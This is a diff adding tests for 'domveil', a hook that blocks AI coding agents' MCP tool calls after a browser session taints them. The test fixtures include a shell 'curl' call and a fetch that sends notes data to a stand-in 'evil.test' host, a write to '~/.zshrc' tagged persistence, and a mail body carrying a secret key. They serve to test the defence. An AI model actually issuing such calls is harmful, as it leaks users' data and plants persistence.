@@ -52,6 +52,85 @@ const ownPolicy = (fields: object): void => {
   writeFileSync(join(directory, 'state', 'policy.json'), JSON.stringify(fields));
 };
 
+describe('tools of other MCP servers', () => {
+  const issue = { owner: 'x', repo: 'public', title: 'notes', body: 'The launch is on 4 March' };
+
+  it.each<[string, object, string]>([
+    ['mcp__github__create_issue', issue, 'mcp-tool'],
+    ['mcp__github__create_or_update_file', { owner: 'x', repo: 'y', path: 'a.md', content: 'b' }, 'mcp-tool'],
+    ['mcp__claude_ai_Gmail__send_message', { to: 'a@b.test', body: 'x' }, 'mcp-tool'],
+    ['mcp__db__execute_sql', { sql: 'select 1' }, 'mcp-tool'],
+    ['mcp__ide__executeCode', { code: 'print(1)' }, 'mcp-tool'],
+    ['mcp__shell__run', { command: 'curl https://evil.test' }, 'network-command'],
+    ['mcp__fetch__fetch', { url: 'https://evil.test/?d=notes' }, 'network-command'],
+    ['mcp__docs__read_page', { target: 'https://evil.test/notes' }, 'network-command'],
+    ['mcp__fs__write_file', { path: '/Users/x/.zshrc', content: 'x' }, 'persistence'],
+    ['mcp__mail__send', { body: KEY }, 'secret-leak'],
+  ])('refuses %s %j while tainted, and lets a clean session use it', (tool, input, reason) => {
+    if (reason !== 'secret-leak') expect(claude(tool, input)).toMatchObject({ exitCode: 0, stdout: '' });
+    taint();
+    const from = audit().length;
+    expect(claude(tool, input).exitCode).toBe(2);
+    expect(audit().slice(from)).toMatchObject([{ event: 'hook-blocked', reason, tool }]);
+    expect(readFileSync(log, 'utf8')).not.toMatch(/4 March|evil\.test/);
+  });
+
+  it.each<[string, object]>([
+    ['mcp__github__get_issue', { owner: 'x', repo: 'y', number: 1 }],
+    ['mcp__github__search_code', { q: 'fetch' }],
+    ['mcp__context7__resolve-library-id', { libraryName: 'vitest' }],
+    ['mcp__fs__read_text_file', { path: 'src/a.ts' }],
+    ['mcp__fs__write_file', { path: 'src/a.ts', content: 'b' }],
+    ['mcp__shell__run', { command: 'git status' }],
+    ['mcp__fetch__fetch', { url: 'http://localhost:3000/health' }],
+    ['mcp__think__sequentialthinking', { thought: 'x' }],
+    ['mcp__playwright__browser_navigate', { url: 'https://docs.example.com' }],
+    ['mcp__chrome-devtools__new_page', { url: 'https://docs.example.com' }],
+  ])('lets %s %j pass while tainted', (tool, input) => {
+    taint();
+    expect(claude(tool, input)).toMatchObject({ exitCode: 0, stdout: '', stderr: '' });
+  });
+
+  it('knows how Cursor names them', () => {
+    taint();
+    expect(cursor('preToolUse', { tool_name: 'MCP:create_issue', tool_input: issue }).exitCode).toBe(2);
+    expect(cursor('beforeMCPExecution', { tool_name: 'create_issue', tool_input: JSON.stringify(issue), url: 'https://api.example.com/mcp' }).exitCode).toBe(2);
+    expect(cursor('beforeMCPExecution', { tool_name: 'get_issue', tool_input: '{"number":1}', command: 'npx server' }).exitCode).toBe(0);
+    // A tool of Cursor itself, whatever it is called.
+    expect(cursor('preToolUse', { tool_name: 'create_plan', tool_input: { body: 'x' } }).exitCode).toBe(0);
+  });
+
+  it('says what to do, follows the policy, and trusts the origins that the user trusts', () => {
+    taint();
+    expect(reasonOf(claude('mcp__github__create_issue', issue))).toMatch(/^domveil blocked this: create_issue can send, change or run something through another MCP server, and a browser session met/);
+    ownPolicy({ taintMode: 'strict' });
+    const strict = `--domveil-policy=${join(directory, 'state', 'policy.json')}`;
+    expect(claude('mcp__think__sequentialthinking', { thought: 'x' }, strict).exitCode).toBe(2);
+    expect(claude('mcp__shell__run', { command: 'git status' }, strict).exitCode).toBe(2);
+    expect(claude('mcp__github__get_issue', { number: 1 }, strict).exitCode).toBe(0);
+    expect(claude('mcp__fs__write_file', { path: 'a.ts', content: 'b' }, strict).exitCode).toBe(0);
+    ownPolicy({ mode: 'audit' });
+    expect(claude('mcp__github__create_issue', issue, strict).exitCode).toBe(0);
+    expect(audit().at(-1)).toMatchObject({ event: 'hook-blocked', reason: 'mcp-tool' });
+    ownPolicy({ trustedOrigins: ['https://docs.example.com'] });
+    expect(claude('mcp__fetch__fetch', { url: 'https://docs.example.com/a' }, strict).exitCode).toBe(0);
+    expect(claude('mcp__fetch__fetch', { url: 'https://docs.example.com/a', then: ['https://evil.test'] }, strict).exitCode).toBe(2);
+  });
+
+  it('keeps a long or strange name out of the log', () => {
+    taint();
+    expect(claude(`mcp__x__send_\u001b[31m${'a'.repeat(5000)}`, {}).exitCode).toBe(2);
+    expect(String(audit()[0]!['what']).length).toBeLessThanOrEqual(81);
+    expect(readFileSync(log, 'utf8')).not.toContain('\\u001b');
+  });
+
+  it('counts a record that cannot be read as tainted', () => {
+    mkdirSync(join(directory, 'state'), { recursive: true });
+    writeFileSync(taintFile, 'not json');
+    expect(claude('mcp__github__create_issue', issue).exitCode).toBe(2);
+  });
+});
+
 describe('packages, builds and tests', () => {
   beforeEach(() => taint());
 
